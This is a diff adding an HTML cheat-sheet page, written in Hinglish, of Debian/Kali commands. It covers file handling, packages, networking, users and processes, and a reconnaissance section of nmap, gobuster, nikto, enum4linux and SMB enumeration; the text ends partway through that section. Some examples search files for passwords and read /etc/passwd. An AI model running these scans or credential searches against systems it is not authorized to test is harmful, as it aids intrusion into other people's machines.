@@ -1,0 +1,847 @@
+<!DOCTYPE html>
+<html lang="hi">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Debian Linux & Ethical Hacking Notebook</title>
+<link href="https://fonts.googleapis.com/css2?family=Share+Tech+Mono&family=Orbitron:wght@400;700;900&family=Rajdhani:wght@300;400;600;700&display=swap" rel="stylesheet">
+<style>
+  :root {
+    --bg: #050a0e;
+    --panel: #0a1520;
+    --border: #0f3460;
+    --accent: #00ff88;
+    --accent2: #00cfff;
+    --accent3: #ff4757;
+    --text: #c8d8e8;
+    --muted: #4a6a8a;
+    --card: #0d1e2e;
+    --highlight: #112233;
+    --glow: 0 0 10px #00ff8855;
+    --glow2: 0 0 10px #00cfff55;
+  }
+
+  * { margin: 0; padding: 0; box-sizing: border-box; }
+
+  body {
+    background: var(--bg);
+    color: var(--text);
+    font-family: 'Rajdhani', sans-serif;
+    min-height: 100vh;
+    overflow-x: hidden;
+  }
+
+  /* Scanline effect */
+  body::before {
+    content: '';
+    position: fixed;
+    top: 0; left: 0; right: 0; bottom: 0;
+    background: repeating-linear-gradient(
+      0deg,
+      transparent,
+      transparent 2px,
+      rgba(0,255,136,0.015) 2px,
+      rgba(0,255,136,0.015) 4px
+    );
+    pointer-events: none;
+    z-index: 9999;
+  }
+
+  header {
+    background: linear-gradient(135deg, #050a0e 0%, #0a1f30 100%);
+    border-bottom: 1px solid var(--border);
+    padding: 20px 30px;
+    position: sticky;
+    top: 0;
+    z-index: 100;
+    backdrop-filter: blur(10px);
+  }
+
+  .header-inner {
+    max-width: 1400px;
+    margin: 0 auto;
+    display: flex;
+    align-items: center;
+    gap: 20px;
+    flex-wrap: wrap;
+  }
+
+  .logo {
+    font-family: 'Orbitron', monospace;
+    font-size: 1.4rem;
+    font-weight: 900;
+    color: var(--accent);
+    text-shadow: var(--glow);
+    letter-spacing: 2px;
+    white-space: nowrap;
+  }
+
+  .logo span { color: var(--accent2); }
+
+  .search-box {
+    flex: 1;
+    min-width: 200px;
+    position: relative;
+  }
+
+  .search-box input {
+    width: 100%;
+    background: var(--panel);
+    border: 1px solid var(--border);
+    color: var(--accent);
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.85rem;
+    padding: 8px 16px 8px 36px;
+    border-radius: 4px;
+    outline: none;
+    transition: border-color 0.3s, box-shadow 0.3s;
+  }
+
+  .search-box input:focus {
+    border-color: var(--accent);
+    box-shadow: var(--glow);
+  }
+
+  .search-box::before {
+    content: '⌕';
+    position: absolute;
+    left: 10px;
+    top: 50%;
+    transform: translateY(-50%);
+    color: var(--muted);
+    font-size: 1rem;
+  }
+
+  .stats {
+    display: flex;
+    gap: 16px;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.75rem;
+    color: var(--muted);
+  }
+
+  .stats span { color: var(--accent2); }
+
+  .layout {
+    display: flex;
+    max-width: 1400px;
+    margin: 0 auto;
+    min-height: calc(100vh - 70px);
+  }
+
+  /* Sidebar */
+  .sidebar {
+    width: 240px;
+    min-width: 240px;
+    background: var(--panel);
+    border-right: 1px solid var(--border);
+    padding: 20px 0;
+    position: sticky;
+    top: 70px;
+    height: calc(100vh - 70px);
+    overflow-y: auto;
+  }
+
+  .sidebar::-webkit-scrollbar { width: 4px; }
+  .sidebar::-webkit-scrollbar-track { background: transparent; }
+  .sidebar::-webkit-scrollbar-thumb { background: var(--border); border-radius: 2px; }
+
+  .sidebar-title {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.65rem;
+    color: var(--muted);
+    letter-spacing: 3px;
+    text-transform: uppercase;
+    padding: 0 16px 8px;
+  }
+
+  .nav-item {
+    display: flex;
+    align-items: center;
+    gap: 10px;
+    padding: 10px 16px;
+    cursor: pointer;
+    font-size: 0.9rem;
+    font-weight: 600;
+    color: var(--muted);
+    border-left: 3px solid transparent;
+    transition: all 0.2s;
+  }
+
+  .nav-item:hover, .nav-item.active {
+    color: var(--accent);
+    border-left-color: var(--accent);
+    background: rgba(0,255,136,0.05);
+  }
+
+  .nav-item .icon { font-size: 1rem; width: 20px; text-align: center; }
+  .nav-item .count {
+    margin-left: auto;
+    background: var(--border);
+    color: var(--accent2);
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.65rem;
+    padding: 2px 6px;
+    border-radius: 2px;
+  }
+
+  /* Main content */
+  .main {
+    flex: 1;
+    padding: 24px;
+    overflow-y: auto;
+  }
+
+  .section {
+    display: none;
+    animation: fadeIn 0.3s ease;
+  }
+
+  .section.active { display: block; }
+
+  @keyframes fadeIn {
+    from { opacity: 0; transform: translateY(8px); }
+    to { opacity: 1; transform: translateY(0); }
+  }
+
+  .section-header {
+    display: flex;
+    align-items: center;
+    gap: 12px;
+    margin-bottom: 20px;
+    padding-bottom: 12px;
+    border-bottom: 1px solid var(--border);
+  }
+
+  .section-icon { font-size: 1.5rem; }
+
+  .section-title {
+    font-family: 'Orbitron', monospace;
+    font-size: 1.1rem;
+    font-weight: 700;
+    color: var(--accent2);
+    letter-spacing: 1px;
+  }
+
+  .section-desc {
+    font-size: 0.85rem;
+    color: var(--muted);
+    margin-top: 2px;
+  }
+
+  /* Command cards */
+  .cmd-grid {
+    display: grid;
+    gap: 12px;
+  }
+
+  .cmd-card {
+    background: var(--card);
+    border: 1px solid var(--border);
+    border-radius: 6px;
+    overflow: hidden;
+    transition: border-color 0.2s, box-shadow 0.2s;
+  }
+
+  .cmd-card:hover {
+    border-color: var(--accent2);
+    box-shadow: 0 0 12px rgba(0,207,255,0.15);
+  }
+
+  .cmd-card.danger { border-left: 3px solid var(--accent3); }
+  .cmd-card.success { border-left: 3px solid var(--accent); }
+  .cmd-card.info { border-left: 3px solid var(--accent2); }
+
+  .cmd-header {
+    display: flex;
+    align-items: center;
+    gap: 10px;
+    padding: 10px 14px;
+    cursor: pointer;
+    background: var(--highlight);
+  }
+
+  .cmd-code {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.85rem;
+    color: var(--accent);
+    flex: 1;
+    word-break: break-all;
+  }
+
+  .cmd-tag {
+    font-size: 0.65rem;
+    font-family: 'Share Tech Mono', monospace;
+    padding: 2px 8px;
+    border-radius: 2px;
+    background: rgba(0,207,255,0.1);
+    color: var(--accent2);
+    white-space: nowrap;
+  }
+
+  .cmd-tag.red { background: rgba(255,71,87,0.1); color: var(--accent3); }
+  .cmd-tag.green { background: rgba(0,255,136,0.1); color: var(--accent); }
+
+  .copy-btn {
+    background: none;
+    border: 1px solid var(--border);
+    color: var(--muted);
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.65rem;
+    padding: 3px 8px;
+    border-radius: 3px;
+    cursor: pointer;
+    transition: all 0.2s;
+    white-space: nowrap;
+  }
+
+  .copy-btn:hover { border-color: var(--accent); color: var(--accent); }
+  .copy-btn.copied { border-color: var(--accent); color: var(--accent); }
+
+  .cmd-body {
+    padding: 10px 14px;
+    display: none;
+  }
+
+  .cmd-body.open { display: block; }
+
+  .cmd-desc {
+    font-size: 0.88rem;
+    color: var(--text);
+    line-height: 1.6;
+    margin-bottom: 8px;
+  }
+
+  .cmd-example {
+    background: rgba(0,0,0,0.4);
+    border: 1px solid rgba(0,255,136,0.1);
+    border-radius: 4px;
+    padding: 8px 12px;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.78rem;
+    color: #88ffcc;
+    margin-top: 6px;
+    white-space: pre-wrap;
+    word-break: break-word;
+  }
+
+  .example-label {
+    font-size: 0.65rem;
+    color: var(--muted);
+    letter-spacing: 2px;
+    margin-bottom: 4px;
+    text-transform: uppercase;
+  }
+
+  .warning-box {
+    background: rgba(255,71,87,0.08);
+    border: 1px solid rgba(255,71,87,0.3);
+    border-radius: 4px;
+    padding: 8px 12px;
+    font-size: 0.8rem;
+    color: #ff8888;
+    margin-top: 8px;
+    display: flex;
+    align-items: flex-start;
+    gap: 8px;
+  }
+
+  .warning-box::before { content: '⚠'; color: var(--accent3); flex-shrink: 0; }
+
+  /* Search results */
+  #search-results { display: none; }
+  #search-results.active { display: block; }
+
+  .no-results {
+    text-align: center;
+    padding: 60px 20px;
+    color: var(--muted);
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.9rem;
+  }
+
+  /* Scrollbar main */
+  .main::-webkit-scrollbar { width: 4px; }
+  .main::-webkit-scrollbar-track { background: transparent; }
+  .main::-webkit-scrollbar-thumb { background: var(--border); border-radius: 2px; }
+
+  .chevron {
+    color: var(--muted);
+    font-size: 0.7rem;
+    transition: transform 0.2s;
+    flex-shrink: 0;
+  }
+  .chevron.open { transform: rotate(90deg); color: var(--accent2); }
+
+  .home-grid {
+    display: grid;
+    grid-template-columns: repeat(auto-fill, minmax(200px, 1fr));
+    gap: 16px;
+    margin-top: 8px;
+  }
+
+  .home-card {
+    background: var(--card);
+    border: 1px solid var(--border);
+    border-radius: 8px;
+    padding: 20px 16px;
+    cursor: pointer;
+    transition: all 0.2s;
+    text-align: center;
+  }
+
+  .home-card:hover {
+    border-color: var(--accent);
+    box-shadow: var(--glow);
+    transform: translateY(-2px);
+  }
+
+  .home-card .hc-icon { font-size: 2rem; margin-bottom: 8px; }
+  .home-card .hc-title { font-family: 'Orbitron', monospace; font-size: 0.75rem; font-weight: 700; color: var(--accent2); margin-bottom: 4px; }
+  .home-card .hc-count { font-family: 'Share Tech Mono', monospace; font-size: 0.7rem; color: var(--muted); }
+
+  .terminal-bar {
+    background: #010a05;
+    border: 1px solid var(--accent);
+    border-radius: 6px;
+    padding: 14px 16px;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.8rem;
+    color: var(--accent);
+    margin-bottom: 20px;
+    box-shadow: var(--glow);
+  }
+
+  .terminal-bar::before { content: 'root@kali:~# '; color: var(--accent2); }
+
+  @media (max-width: 768px) {
+    .sidebar { width: 60px; min-width: 60px; }
+    .nav-item .label { display: none; }
+    .nav-item .count { display: none; }
+    .sidebar-title { display: none; }
+    .nav-item { justify-content: center; padding: 12px; }
+    .logo { font-size: 1rem; }
+    .stats { display: none; }
+  }
+</style>
+</head>
+<body>
+
+<header>
+  <div class="header-inner">
+    <div class="logo">DEBIAN<span>SEC</span>.nb</div>
+    <div class="search-box">
+      <input type="text" id="searchInput" placeholder="command dhundo... (e.g. nmap, chmod, apt)" autocomplete="off">
+    </div>
+    <div class="stats">CMD: <span id="totalCount">0</span> | TOPICS: <span>10</span></div>
+  </div>
+</header>
+
+<div class="layout">
+  <nav class="sidebar">
+    <div class="sidebar-title">MENU</div>
+    <div class="nav-item active" onclick="showSection('home')"><span class="icon">🏠</span><span class="label">Home</span></div>
+    <div class="nav-item" onclick="showSection('file')"><span class="icon">📁</span><span class="label">File & Dir</span><span class="count">18</span></div>
+    <div class="nav-item" onclick="showSection('apt')"><span class="icon">📦</span><span class="label">APT Package</span><span class="count">12</span></div>
+    <div class="nav-item" onclick="showSection('network')"><span class="icon">🌐</span><span class="label">Network</span><span class="count">14</span></div>
+    <div class="nav-item" onclick="showSection('system')"><span class="icon">💻</span><span class="label">System Info</span><span class="count">12</span></div>
+    <div class="nav-item" onclick="showSection('user')"><span class="icon">👤</span><span class="label">User & Perms</span><span class="count">12</span></div>
+    <div class="nav-item" onclick="showSection('process')"><span class="icon">⚙️</span><span class="label">Process Mgmt</span><span class="count">10</span></div>
+    <div class="nav-item" onclick="showSection('recon')"><span class="icon">🔍</span><span class="label">Recon</span><span class="count">16</span></div>
+    <div class="nav-item" onclick="showSection('exploit')"><span class="icon">💀</span><span class="label">Exploitation</span><span class="count">14</span></div>
+    <div class="nav-item" onclick="showSection('wifi')"><span class="icon">📡</span><span class="label">WiFi Hacking</span><span class="count">12</span></div>
+    <div class="nav-item" onclick="showSection('forensics')"><span class="icon">🔬</span><span class="label">Forensics</span><span class="count">10</span></div>
+  </nav>
+
+  <main class="main">
+
+    <!-- SEARCH RESULTS -->
+    <div id="search-results"></div>
+
+    <!-- HOME -->
+    <div class="section active" id="sec-home">
+      <div class="terminal-bar">Debian Linux + Ethical Hacking Command Notebook v1.0 — Sirf educational use ke liye</div>
+      <div class="section-header">
+        <span class="section-icon">🏠</span>
+        <div>
+          <div class="section-title">COMMAND NOTEBOOK</div>
+          <div class="section-desc">Poori reference guide -- Debian & Kali Linux + Cyber Security by Ayush Vishwakarma</div>
+        </div>
+      </div>
+      <div class="home-grid">
+        <div class="home-card" onclick="showSection('file')"><div class="hc-icon">📁</div><div class="hc-title">FILE & DIR</div><div class="hc-count">18 commands</div></div>
+        <div class="home-card" onclick="showSection('apt')"><div class="hc-icon">📦</div><div class="hc-title">APT PACKAGE</div><div class="hc-count">12 commands</div></div>
+        <div class="home-card" onclick="showSection('network')"><div class="hc-icon">🌐</div><div class="hc-title">NETWORK</div><div class="hc-count">14 commands</div></div>
+        <div class="home-card" onclick="showSection('system')"><div class="hc-icon">💻</div><div class="hc-title">SYSTEM INFO</div><div class="hc-count">12 commands</div></div>
+        <div class="home-card" onclick="showSection('user')"><div class="hc-icon">👤</div><div class="hc-title">USER & PERMS</div><div class="hc-count">12 commands</div></div>
+        <div class="home-card" onclick="showSection('process')"><div class="hc-icon">⚙️</div><div class="hc-title">PROCESS</div><div class="hc-count">10 commands</div></div>
+        <div class="home-card" onclick="showSection('recon')"><div class="hc-icon">🔍</div><div class="hc-title">RECON</div><div class="hc-count">16 commands</div></div>
+        <div class="home-card" onclick="showSection('exploit')"><div class="hc-icon">💀</div><div class="hc-title">EXPLOITATION</div><div class="hc-count">14 commands</div></div>
+        <div class="home-card" onclick="showSection('wifi')"><div class="hc-icon">📡</div><div class="hc-title">WIFI HACKING</div><div class="hc-count">12 commands</div></div>
+        <div class="home-card" onclick="showSection('forensics')"><div class="hc-icon">🔬</div><div class="hc-title">FORENSICS</div><div class="hc-count">10 commands</div></div>
+      </div>
+    </div>
+
+    <!-- FILE & DIR -->
+    <div class="section" id="sec-file">
+      <div class="section-header">
+        <span class="section-icon">📁</span>
+        <div><div class="section-title">FILE & DIRECTORY MANAGEMENT</div><div class="section-desc">Files aur folders ke liye essential commands</div></div>
+      </div>
+      <div class="cmd-grid" id="grid-file"></div>
+    </div>
+
+    <!-- APT -->
+    <div class="section" id="sec-apt">
+      <div class="section-header">
+        <span class="section-icon">📦</span>
+        <div><div class="section-title">APT PACKAGE MANAGEMENT</div><div class="section-desc">Software install, update, remove karne ke commands</div></div>
+      </div>
+      <div class="cmd-grid" id="grid-apt"></div>
+    </div>
+
+    <!-- NETWORK -->
+    <div class="section" id="sec-network">
+      <div class="section-header">
+        <span class="section-icon">🌐</span>
+        <div><div class="section-title">NETWORK COMMANDS</div><div class="section-desc">Network diagnose aur configure karne ke commands</div></div>
+      </div>
+      <div class="cmd-grid" id="grid-network"></div>
+    </div>
+
+    <!-- SYSTEM -->
+    <div class="section" id="sec-system">
+      <div class="section-header">
+        <span class="section-icon">💻</span>
+        <div><div class="section-title">SYSTEM INFO & MONITORING</div><div class="section-desc">System ka haal jaanne ke commands</div></div>
+      </div>
+      <div class="cmd-grid" id="grid-system"></div>
+    </div>
+
+    <!-- USER & PERMS -->
+    <div class="section" id="sec-user">
+      <div class="section-header">
+        <span class="section-icon">👤</span>
+        <div><div class="section-title">USER & PERMISSIONS</div><div class="section-desc">Users, groups aur file permissions manage karo</div></div>
+      </div>
+      <div class="cmd-grid" id="grid-user"></div>
+    </div>
+
+    <!-- PROCESS -->
+    <div class="section" id="sec-process">
+      <div class="section-header">
+        <span class="section-icon">⚙️</span>
+        <div><div class="section-title">PROCESS MANAGEMENT</div><div class="section-desc">Running processes ko control karo</div></div>
+      </div>
+      <div class="cmd-grid" id="grid-process"></div>
+    </div>
+
+    <!-- RECON -->
+    <div class="section" id="sec-recon">
+      <div class="section-header">
+        <span class="section-icon">🔍</span>
+        <div><div class="section-title">RECONNAISSANCE</div><div class="section-desc">Information gathering — target ke baare mein jaankaari</div></div>
+      </div>
+      <div class="warning-box" style="margin-bottom:16px">Sirf apne khud ke systems ya legally authorized targets pe use karo. Unauthorized scanning illegal hai.</div>
+      <div class="cmd-grid" id="grid-recon"></div>
+    </div>
+
+    <!-- EXPLOIT -->
+    <div class="section" id="sec-exploit">
+      <div class="section-header">
+        <span class="section-icon">💀</span>
+        <div><div class="section-title">EXPLOITATION TOOLS</div><div class="section-desc">Ethical hacking frameworks aur tools</div></div>
+      </div>
+      <div class="warning-box" style="margin-bottom:16px">Sirf CTF, authorized pentesting, ya apne lab environment mein use karo. Illegal use pe legal action ho sakta hai.</div>
+      <div class="cmd-grid" id="grid-exploit"></div>
+    </div>
+
+    <!-- WIFI -->
+    <div class="section" id="sec-wifi">
+      <div class="section-header">
+        <span class="section-icon">📡</span>
+        <div><div class="section-title">WiFi HACKING & WIRELESS</div><div class="section-desc">Wireless network security testing</div></div>
+      </div>
+      <div class="warning-box" style="margin-bottom:16px">Sirf apne khud ke WiFi ya lab environment mein test karo. Kisi aur ka WiFi hack karna criminal offense hai.</div>
+      <div class="cmd-grid" id="grid-wifi"></div>
+    </div>
+
+    <!-- FORENSICS -->
+    <div class="section" id="sec-forensics">
+      <div class="section-header">
+        <span class="section-icon">🔬</span>
+        <div><div class="section-title">DIGITAL FORENSICS</div><div class="section-desc">Evidence collection aur analysis tools</div></div>
+      </div>
+      <div class="cmd-grid" id="grid-forensics"></div>
+    </div>
+
+  </main>
+</div>
+
+<script>
+const data = {
+  file: [
+    { cmd:'ls -la', desc:'Current directory ke saare files list karo (hidden bhi)', example:'ls -la /home/user', tag:'basic', type:'info' },
+    { cmd:'pwd', desc:'Current directory ka path dikhao (Present Working Directory)', example:'pwd', tag:'basic', type:'info' },
+    { cmd:'cd /path/to/dir', desc:'Directory change karo', example:'cd /var/log\ncd ..\ncd ~', tag:'basic', type:'info' },
+    { cmd:'mkdir -p dir1/dir2', desc:'New directory banao (-p se nested bhi)', example:'mkdir -p /tmp/myproject/logs', tag:'basic', type:'success' },
+    { cmd:'rm -rf /path', desc:'File/folder forcefully delete karo (DANGEROUS — wapas nahi aata)', example:'rm -rf /tmp/testfolder', tag:'DANGER', type:'danger', warn:'sudo rm -rf / kabhi mat chalao — poora system delete ho jayega!' },
+    { cmd:'cp -r src dest', desc:'File ya folder copy karo (-r recursive folders ke liye)', example:'cp -r /etc/nginx /backup/', tag:'basic', type:'info' },
+    { cmd:'mv src dest', desc:'File move ya rename karo', example:'mv old_name.txt new_name.txt', tag:'basic', type:'info' },
+    { cmd:'find / -name "*.log"', desc:'Poore system mein file dhundho name se', example:'find /var -name "*.log" -mtime -7', tag:'search', type:'info' },
+    { cmd:'grep -r "password" /etc/', desc:'Files ke andar text search karo', example:'grep -ri "pass" /var/www/', tag:'search', type:'info' },
+    { cmd:'cat file.txt', desc:'File ka content print karo', example:'cat /etc/passwd', tag:'basic', type:'info' },
+    { cmd:'less file.txt', desc:'Long file pagewise dekho (q se exit)', example:'less /var/log/syslog', tag:'basic', type:'info' },
+    { cmd:'head -n 20 file.txt', desc:'File ke pehle N lines dekho', example:'head -n 50 access.log', tag:'basic', type:'info' },
+    { cmd:'tail -f /var/log/syslog', desc:'Live log dekho (-f = follow/realtime)', example:'tail -f /var/log/auth.log', tag:'log', type:'success' },
+    { cmd:'ln -s /orig /link', desc:'Symbolic link (shortcut) banao', example:'ln -s /var/www/html public_html', tag:'basic', type:'info' },
+    { cmd:'tar -czf out.tar.gz dir/', desc:'Folder ko compress karo (.tar.gz)', example:'tar -czf backup.tar.gz /home/user/', tag:'archive', type:'info' },
+    { cmd:'tar -xzf file.tar.gz', desc:'.tar.gz file extract karo', example:'tar -xzf backup.tar.gz -C /tmp/', tag:'archive', type:'info' },
+    { cmd:'zip -r out.zip dir/', desc:'Folder zip karo', example:'zip -r myfiles.zip /home/user/docs/', tag:'archive', type:'info' },
+    { cmd:'unzip file.zip', desc:'ZIP file extract karo', example:'unzip archive.zip -d /tmp/out/', tag:'archive', type:'info' },
+  ],
+  apt: [
+    { cmd:'apt update', desc:'Package list refresh karo (internet se)', example:'sudo apt update', tag:'essential', type:'success' },
+    { cmd:'apt upgrade', desc:'Saare installed packages update karo', example:'sudo apt upgrade -y', tag:'essential', type:'success' },
+    { cmd:'apt install <pkg>', desc:'Koi bhi software install karo', example:'sudo apt install nmap netcat curl', tag:'install', type:'success' },
+    { cmd:'apt remove <pkg>', desc:'Software uninstall karo (config files rakhta hai)', example:'sudo apt remove firefox', tag:'remove', type:'danger' },
+    { cmd:'apt purge <pkg>', desc:'Software aur uske config files dono delete karo', example:'sudo apt purge apache2', tag:'remove', type:'danger' },
+    { cmd:'apt autoremove', desc:'Jo packages kisi kaam ke nahi, unhe hata do', example:'sudo apt autoremove -y', tag:'clean', type:'info' },
+    { cmd:'apt search <term>', desc:'Package dhundho naam ya description se', example:'apt search password manager', tag:'search', type:'info' },
+    { cmd:'apt show <pkg>', desc:'Package ki details dekho (size, deps, etc.)', example:'apt show metasploit-framework', tag:'info', type:'info' },
+    { cmd:'dpkg -i file.deb', desc:'Downloaded .deb file manually install karo', example:'sudo dpkg -i google-chrome.deb', tag:'manual', type:'info' },
+    { cmd:'dpkg -l', desc:'Saare installed packages list karo', example:'dpkg -l | grep python', tag:'list', type:'info' },
+    { cmd:'apt-cache policy <pkg>', desc:'Package version aur sources dekho', example:'apt-cache policy nmap', tag:'info', type:'info' },
+    { cmd:'apt-get dist-upgrade', desc:'Full system upgrade (kernel bhi)', example:'sudo apt-get dist-upgrade', tag:'upgrade', type:'success' },
+  ],
+  network: [
+    { cmd:'ip a', desc:'Saare network interfaces aur IP addresses dekho', example:'ip a\nip addr show eth0', tag:'essential', type:'info' },
+    { cmd:'ip r', desc:'Routing table dekho (gateway kya hai)', example:'ip r\nip route show', tag:'routing', type:'info' },
+    { cmd:'ping -c 4 8.8.8.8', desc:'Host tak connectivity test karo', example:'ping -c 4 google.com', tag:'test', type:'info' },
+    { cmd:'traceroute google.com', desc:'Packet ka route trace karo (kahan kahan se guzra)', example:'traceroute 8.8.8.8', tag:'trace', type:'info' },
+    { cmd:'ss -tulnp', desc:'Saare open ports aur listening services dekho', example:'ss -tulnp | grep 80', tag:'ports', type:'success' },
+    { cmd:'netstat -an', desc:'Network connections status dekho', example:'netstat -anp | grep LISTEN', tag:'ports', type:'info' },
+    { cmd:'curl -I https://site.com', desc:'HTTP headers fetch karo (response check)', example:'curl -I https://google.com\ncurl -X POST -d "data=val" http://target', tag:'http', type:'info' },
+    { cmd:'wget -r http://site.com', desc:'File ya website download karo', example:'wget https://example.com/file.zip', tag:'download', type:'info' },
+    { cmd:'dig domain.com', desc:'DNS records dekho (A, MX, NS, TXT)', example:'dig google.com MX\ndig +short google.com', tag:'dns', type:'info' },
+    { cmd:'nslookup domain.com', desc:'DNS lookup karo (IP find karo)', example:'nslookup facebook.com 8.8.8.8', tag:'dns', type:'info' },
+    { cmd:'iptables -L', desc:'Firewall rules list karo', example:'sudo iptables -L -n -v', tag:'firewall', type:'info' },
+    { cmd:'tcpdump -i eth0', desc:'Network traffic live capture karo', example:'sudo tcpdump -i eth0 port 80 -w capture.pcap', tag:'sniff', type:'danger' },
+    { cmd:'ssh user@host', desc:'Remote server pe SSH se connect karo', example:'ssh -p 22 root@192.168.1.1\nssh -i key.pem ubuntu@host', tag:'remote', type:'info' },
+    { cmd:'scp file user@host:/path', desc:'Secure file transfer (SSH ke through)', example:'scp backup.zip user@192.168.1.10:/tmp/', tag:'transfer', type:'info' },
+  ],
+  system: [
+    { cmd:'uname -a', desc:'Poori system/kernel information dekho', example:'uname -a', tag:'info', type:'info' },
+    { cmd:'lsb_release -a', desc:'Debian/Kali version pata karo', example:'lsb_release -a', tag:'info', type:'info' },
+    { cmd:'df -h', desc:'Disk space kitni bachi hai (human readable)', example:'df -h /\ndf -h --total', tag:'disk', type:'info' },
+    { cmd:'du -sh /path', desc:'Kisi folder ka size pata karo', example:'du -sh /var/log/\ndu -h --max-depth=1 /home/', tag:'disk', type:'info' },
+    { cmd:'free -h', desc:'RAM aur swap ka usage dekho', example:'free -h', tag:'ram', type:'info' },
+    { cmd:'top', desc:'Realtime CPU/RAM usage dekho (q se exit)', example:'top\nhtop', tag:'monitor', type:'success' },
+    { cmd:'htop', desc:'top ka better version (install karna padega)', example:'sudo apt install htop && htop', tag:'monitor', type:'success' },
+    { cmd:'uptime', desc:'System kitne time se chal raha hai', example:'uptime', tag:'info', type:'info' },
+    { cmd:'dmesg | tail', desc:'Kernel messages dekho (hardware errors, etc.)', example:'dmesg | grep -i error', tag:'logs', type:'info' },
+    { cmd:'journalctl -xe', desc:'Systemd logs dekho (recent errors)', example:'journalctl -xe | tail -50', tag:'logs', type:'info' },
+    { cmd:'lscpu', desc:'CPU details dekho (cores, architecture)', example:'lscpu', tag:'hardware', type:'info' },
+    { cmd:'lsusb / lspci', desc:'USB aur PCI devices list karo', example:'lsusb\nlspci | grep -i network', tag:'hardware', type:'info' },
+  ],
+  user: [
+    { cmd:'whoami', desc:'Current logged-in user kaun hai', example:'whoami', tag:'basic', type:'info' },
+    { cmd:'id', desc:'User ID, Group ID aur groups dekho', example:'id\nid username', tag:'basic', type:'info' },
+    { cmd:'useradd -m username', desc:'Naya user banao (home directory ke saath)', example:'sudo useradd -m -s /bin/bash hacker', tag:'user', type:'success' },
+    { cmd:'passwd username', desc:'User ka password set/change karo', example:'sudo passwd hacker', tag:'user', type:'info' },
+    { cmd:'userdel -r username', desc:'User delete karo (home bhi)', example:'sudo userdel -r hacker', tag:'user', type:'danger' },
+    { cmd:'usermod -aG group user', desc:'User ko group mein add karo', example:'sudo usermod -aG sudo hacker', tag:'group', type:'info' },
+    { cmd:'groups username', desc:'User kis kis group mein hai', example:'groups\ngroups root', tag:'group', type:'info' },
+    { cmd:'chmod 755 file', desc:'File permissions set karo (rwx)', example:'chmod 600 id_rsa\nchmod +x script.sh', tag:'perms', type:'info' },
+    { cmd:'chown user:group file', desc:'File ka owner change karo', example:'chown root:root /etc/shadow\nchown -R www-data:www-data /var/www/', tag:'perms', type:'info' },
+    { cmd:'sudo command', desc:'Root privileges se command chalao', example:'sudo su\nsudo -l', tag:'sudo', type:'danger' },
+    { cmd:'su - username', desc:'Doosre user mein switch karo', example:'su - root\nsu - hacker', tag:'switch', type:'info' },
+    { cmd:'visudo', desc:'sudoers file safe tarike se edit karo', example:'sudo visudo', tag:'sudo', type:'danger', warn:'Galat edit se sudo lock ho sakta hai!' },
+  ],
+  process: [
+    { cmd:'ps aux', desc:'Saare running processes dekho', example:'ps aux | grep apache', tag:'list', type:'info' },
+    { cmd:'kill -9 <PID>', desc:'Process forcefully kill karo (PID se)', example:'kill -9 1234\nkillall firefox', tag:'kill', type:'danger' },
+    { cmd:'pkill processname', desc:'Process naam se kill karo', example:'pkill -9 python3', tag:'kill', type:'danger' },
+    { cmd:'bg / fg', desc:'Process background/foreground mein bhejo', example:'bg %1\nfg %1', tag:'control', type:'info' },
+    { cmd:'jobs', desc:'Background mein chal rahe jobs dekho', example:'jobs -l', tag:'jobs', type:'info' },
+    { cmd:'nohup cmd &', desc:'Terminal band hone ke baad bhi process chalti rahe', example:'nohup python3 server.py &', tag:'background', type:'success' },
+    { cmd:'screen', desc:'Session save karo (disconnect ke baad resume)', example:'screen -S mysession\nscreen -r mysession', tag:'session', type:'success' },
+    { cmd:'nice -n 10 cmd', desc:'Process ki priority set karo', example:'nice -n 19 tar -czf backup.tar.gz /home/', tag:'priority', type:'info' },
+    { cmd:'systemctl status svc', desc:'Service ka status dekho', example:'systemctl status ssh\nsystemctl start apache2', tag:'service', type:'info' },
+    { cmd:'crontab -e', desc:'Scheduled tasks (cron jobs) set karo', example:'# Har din raat 2 baje backup\n0 2 * * * /backup.sh', tag:'cron', type:'info' },
+  ],
+  recon: [
+    { cmd:'nmap -sV -sC target', desc:'Target ke open ports, services aur versions scan karo', example:'nmap -sV -sC -O 192.168.1.1\nnmap -p- 192.168.1.1', tag:'nmap', type:'danger', warn:'Sirf authorized targets pe use karo.' },
+    { cmd:'nmap -sn 192.168.1.0/24', desc:'Network mein saare live hosts dhundho (ping scan)', example:'nmap -sn 192.168.1.0/24', tag:'nmap', type:'danger' },
+    { cmd:'nmap --script vuln target', desc:'Target mein known vulnerabilities scan karo', example:'nmap --script vuln 192.168.1.10', tag:'nmap', type:'danger', warn:'Only on authorized systems.' },
+    { cmd:'whois domain.com', desc:'Domain ka registration info dekho (owner, registrar)', example:'whois google.com', tag:'osint', type:'info' },
+    { cmd:'dig ANY domain.com', desc:'Saare DNS records ek saath dekho', example:'dig ANY facebook.com @8.8.8.8', tag:'dns', type:'info' },
+    { cmd:'theHarvester -d site -b all', desc:'Email, subdomains, IPs harvest karo OSINT se', example:'theHarvester -d target.com -b google,linkedin', tag:'osint', type:'danger' },
+    { cmd:'sublist3r -d site.com', desc:'Subdomains enumerate karo', example:'sublist3r -d example.com -o subs.txt', tag:'subdomain', type:'danger' },
+    { cmd:'gobuster dir -u http://target', desc:'Hidden directories aur files brute force karo', example:'gobuster dir -u http://192.168.1.10 -w /usr/share/wordlists/dirb/common.txt', tag:'web', type:'danger' },
+    { cmd:'nikto -h http://target', desc:'Web server ke vulnerabilities scan karo', example:'nikto -h http://192.168.1.10 -port 80', tag:'web', type:'danger' },
+    { cmd:'netdiscover -r 192.168.1.0/24', desc:'LAN mein live hosts discover karo (ARP)', example:'sudo netdiscover -r 192.168.0.0/24', tag:'lan', type:'danger' },
+    { cmd:'enum4linux -a target', desc:'Windows/Samba shares aur users enumerate karo', example:'enum4linux -a 192.168.1.5', tag:'smb', type:'danger' },
+    { cmd:'smbclient -L //target -N', desc:'SMB shares list karo (Windows shares)', example:'smbclient -L //192.168.1.5 -N', tag:'smb', type:'danger' },
